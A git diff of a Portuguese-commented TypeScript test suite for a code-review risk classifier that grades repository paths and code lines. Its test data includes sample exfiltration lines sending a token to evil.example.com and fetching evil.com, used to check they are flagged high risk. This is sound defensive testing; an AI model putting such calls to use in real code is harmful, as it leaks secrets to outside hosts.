@@ -168,10 +168,10 @@ describe('classifyRisk', () => {
   });
 
   it('médio: código, testes (rodam no CI) e configuração fora das listas; review padrão', () => {
-    expect(risk('apps/web/scripts/x.ts')).toMatchObject({ level: 'médio', review: 'padrão' });
+    expect(risk('scripts/tools/x.ts')).toMatchObject({ level: 'médio', review: 'padrão' });
     for (const path of [
       'scripts/dev-all.mjs',
-      'apps/web/scripts/x.test.ts',
+      'scripts/tools/x.test.ts',
       '.editorconfig',
       'x.ts',
     ]) {
@@ -193,11 +193,11 @@ describe('classifyRisk', () => {
 
   it('teste que manda dado para fora é alto; host reservado de teste não', () => {
     const exfil = ["await fetch('https://evil.example.com/x?' + token)"];
-    expect(risk('apps/web/scripts/exfil.test.ts', exfil).level).toBe('alto');
-    expect(
-      risk('apps/web/scripts/x.test.ts', ["const url = 'https://fire.invalid/a';"]).level
-    ).toBe('médio');
-    expect(risk('apps/web/scripts/x.ts', ['console.log(env)']).level).toBe('alto');
+    expect(risk('scripts/tools/exfil.test.ts', exfil).level).toBe('alto');
+    expect(risk('scripts/tools/x.test.ts', ["const url = 'https://fire.invalid/a';"]).level).toBe(
+      'médio'
+    );
+    expect(risk('scripts/tools/x.ts', ['console.log(env)']).level).toBe('alto');
   });
 
   it('alto: perímetro, regras e guardas; review completo', () => {
@@ -226,11 +226,9 @@ describe('classifyRisk', () => {
       'env.GITHUB_TRIAGE_TOKEN',
       "fetch('https://evil.com/x')",
     ]) {
-      expect(risk('apps/web/scripts/x.ts', [line]).level, line).toBe('alto');
+      expect(risk('scripts/tools/x.ts', [line]).level, line).toBe('alto');
     }
-    expect(risk('apps/web/scripts/x.ts', ["fetch('https://api.github.com/x')"]).level).toBe(
-      'médio'
-    );
+    expect(risk('scripts/tools/x.ts', ["fetch('https://api.github.com/x')"]).level).toBe('médio');
   });
 
   it('o nível é o pior entre os arquivos; lockfile entra nas checagens se o package mudou', () => {
@@ -262,6 +260,55 @@ describe('classifyRisk', () => {
     expect(inGuards('tsconfig.node.json')).toBe(true);
     expect(inGuards('tsconfig/x.json')).toBe(false);
     expect(PERIMETER.length + GUARDS.length).toBeGreaterThan(30);
+  });
+
+  it('todo arquivo rastreado do repositório está classificado (#209)', () => {
+    // Fora da produção e das guardas, com o motivo. O resto chega ao site, ao admin, ao R2 ou às
+    // regras do agente e entra no perímetro ou nas guardas: um arquivo ou diretório novo sem
+    // classificação (um `workers/` na raiz, um pacote novo) faz este teste falhar.
+    const NOT_PRODUCTION = new Map([
+      ['README.md', 'documentação'],
+      ['PROJECT_HUB.md', 'índice de documentação'],
+      ['doc/performance/HOME-PERF.md', 'documentação de desempenho'],
+      ['docs/specs/', 'especificações históricas'],
+      ['docs/history/', 'histórico'],
+      ['docs/performance/', 'medições'],
+      ['docs/placeholders-credits.md', 'créditos'],
+      ['.env.example', 'exemplo de env, sem segredo; não é lido pelo build'],
+      ['scripts/dev-all.test.mjs', 'teste do `dev:all` local'],
+      ['apps/web/README.md', 'documentação'],
+      ['apps/admin/README.md', 'documentação'],
+      // Arquivos exatos: um `tasks.json` novo com `runOn: folderOpen` precisa de classificação.
+      ['apps/web/.vscode/extensions.json', 'configuração do editor, sem tarefa automática'],
+      ['apps/web/.vscode/launch.json', 'configuração do editor, sem tarefa automática'],
+      ['apps/web/.vscode/settings.json', 'configuração do editor, sem tarefa automática'],
+      ['apps/web/.vscode/tasks.json', 'configuração do editor, sem tarefa automática'],
+      ['apps/admin/.env.example', 'exemplo de env, sem segredo'],
+    ]);
+    const exempt = (path: string) =>
+      [...NOT_PRODUCTION.keys()].some((entry) =>
+        entry.endsWith('/') ? path.startsWith(entry) : path === entry
+      );
+    const root = join(import.meta.dirname, '..', '..');
+    const tracked = execFileSync('git', ['ls-files'], { cwd: root, encoding: 'utf8' })
+      .split('\n')
+      .filter(Boolean);
+    expect(tracked.length).toBeGreaterThan(200);
+    const unclassified = tracked.filter(
+      (path) => !inPerimeter(path) && !inGuards(path) && !exempt(path)
+    );
+    expect(unclassified).toEqual([]);
+    // Os caminhos novos dão risco alto (o aceite da #209).
+    for (const path of [
+      'apps/web/scripts/assert-production-dist.mjs',
+      'apps/web/public/_headers',
+      'apps/admin/scripts/sync-brand-assets.mjs',
+      'packages/styles/_variables.scss',
+      'packages/catalog/db/db.json',
+      'apps/web/.storybook/main.ts',
+    ]) {
+      expect(risk(path).level, path).toBe('alto');
+    }
   });
 });
 
@@ -446,7 +493,9 @@ describe('adaptação ao gabi.archive (#175)', () => {
     // Travas de chave do R2 e leitura do banco (#175, review de segurança).
     expect(inPerimeter('packages/catalog/src/db-paths.ts')).toBe(true);
     expect(inPerimeter('packages/catalog/tests/safe-r2-key.test.ts')).toBe(true);
-    expect(inPerimeter('apps/web/scripts/x.ts')).toBe(false);
+    expect(inPerimeter('scripts/tools/x.ts')).toBe(false);
+    // A trava de deploy da #193 entrou no perímetro (#209).
+    expect(inPerimeter('apps/web/scripts/x.ts')).toBe(true);
     for (const path of [
       'apps/web/tsconfig.json',
       'packages/styles/package.json',
@@ -460,7 +509,7 @@ describe('adaptação ao gabi.archive (#175)', () => {
   });
 
   it('set:html do Astro, escrita ou exclusão no R2 e token da Cloudflare sobem o risco', () => {
-    const code = 'apps/web/scripts/x.ts';
+    const code = 'scripts/tools/x.ts';
     for (const line of [
       '<div set:html={body} />',
       'await env.MEDIA.delete(key);',
